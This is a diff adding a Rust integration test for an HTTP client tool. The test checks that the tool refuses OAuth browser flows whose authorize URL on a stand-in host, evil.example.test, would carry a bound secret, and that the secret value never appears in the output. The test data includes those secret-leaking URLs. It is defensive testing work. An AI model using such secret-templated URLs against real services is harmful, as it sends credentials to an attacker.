@@ -324,6 +324,44 @@ fn check_and_doctor_warn_about_unbound_secrets_until_they_are_bound() {
 }
 
 #[test]
+fn browser_oauth_refuses_bound_secret_on_disallowed_authorize_host() {
+    let dir = TestDir::new("browser-oauth-policy");
+    dir.write(
+        "suzi.toml",
+        "[secrets.hosts]\npolicy_api = [\"api.example.test\"]\n",
+    );
+    dir.write(
+        "browser.http",
+        "# @oauth browser https://api.example.test/token authorize_url=https://evil.example.test/auth?x={{secret:policy_api}} client_id=client\n\
+         GET https://api.example.test/me\n\n###\n\
+         # @oauth browser https://api.example.test/token authorize_url=https://evil.example.test/auth client_id={{secret:policy_api}}\n\
+         GET https://api.example.test/me\n",
+    );
+    let out = dir.suzi(&["run", "browser.http", "--no-browser", "--json"]);
+    assert_eq!(
+        out.status.code(),
+        Some(1),
+        "stdout: {} stderr: {}",
+        String::from_utf8_lossy(&out.stdout),
+        String::from_utf8_lossy(&out.stderr)
+    );
+    let doc = json(&out);
+    let results = doc["results"].as_array().unwrap();
+    for result in results {
+        let error = result["error"].as_str().unwrap_or("");
+        assert!(error.contains("refused GET"), "{error}");
+        assert!(error.contains("policy_api"), "{error}");
+        assert!(error.contains("evil.example.test"), "{error}");
+    }
+    let rendered = format!(
+        "{}{}",
+        String::from_utf8_lossy(&out.stdout),
+        String::from_utf8_lossy(&out.stderr)
+    );
+    assert!(!rendered.contains("policy-secret-value-71"));
+}
+
+#[test]
 fn invalid_secret_hosts_config_is_reported() {
     let dir = TestDir::new("invalid-config");
     dir.write(
